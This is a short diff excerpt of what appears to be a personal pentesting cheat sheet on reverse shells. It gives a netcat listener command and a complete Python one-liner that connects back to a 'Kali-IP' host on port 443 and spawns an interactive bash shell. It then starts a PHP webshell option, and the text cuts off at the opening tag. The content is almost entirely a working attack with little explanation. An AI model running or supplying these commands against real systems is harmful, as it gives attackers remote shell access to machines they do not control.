@@ -10,16 +10,20 @@ reverse shells
 on device connecting from nc -nlvp port#
 
 then on the connecting to device do one of the following options
+
 #
 #
+
+
 if python run
 python -c 'import pty;import socket,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("Kali-IP",443));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/bash")'
 
 
 
+#
+#
 
-#
-#
+
 if php file/webshell run 
 
 <?php
